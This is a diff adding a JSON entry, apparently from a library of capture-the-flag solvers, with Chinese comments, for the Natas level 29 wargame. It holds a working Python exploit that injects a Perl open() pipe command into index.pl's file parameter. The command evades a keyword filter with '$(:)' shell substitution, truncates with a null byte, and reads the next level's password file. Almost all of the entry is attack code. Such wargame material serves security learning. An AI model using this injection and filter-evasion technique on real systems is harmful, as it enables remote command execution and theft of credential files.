@@ -1,0 +1,7 @@
+{
+  "id": "natas-perl-pipe-exec",
+  "title": "Natas29：index.pl file 参数 Perl open() 管道注入（|cmd%00）读 natas30",
+  "purpose": "natas29 用 Perl open() 读 file 参数，mode '|' 把它当命令管道；用 %00 截断并 nat$(:)as 绕过过滤读取 natas30 口令。",
+  "code": "# NATAS_PERL_PIPE_EXEC: index.pl file 参数 Perl open() 管道注入（|cmd%00）读 natas30\nimport base64\nimport re\nimport requests\n\nBASE = \"__BASE__\"\nUSER = \"__USER__\"\nPASSWORD = \"__PASSWORD__\"\nTARGET = \"__TARGET__\"   # natas{level+1}\n\nsession = requests.Session(); session.trust_env = False\nsession.headers.update({\n    \"Authorization\": \"Basic \" + base64.b64encode(f\"{USER}:{PASSWORD}\".encode()).decode()\n})\n\n# Perl open($fh, \"|CMD\") 把文件当命令管道；用 %00 截断，用 nat$(:)as 绕过 \"meeeeeep!\" 的 natas 过滤\npayload = \"|cat /etc/nat$(:)as_webpass/nat$(:)as\" + TARGET[5:] + \"\\x00\"\nresp = session.get(BASE + \"index.pl\", params={\"file\": payload}, timeout=15)\npws = [p for p in re.findall(r\"[A-Za-z0-9]{32}\", resp.text) if p != PASSWORD]\nprint(\"RESULT:\", pws, flush=True)\nprint(resp.text, flush=True)\n",
+  "note": "只对 natas29 模式、页面为 index.pl + name=file 时执行一次。"
+}
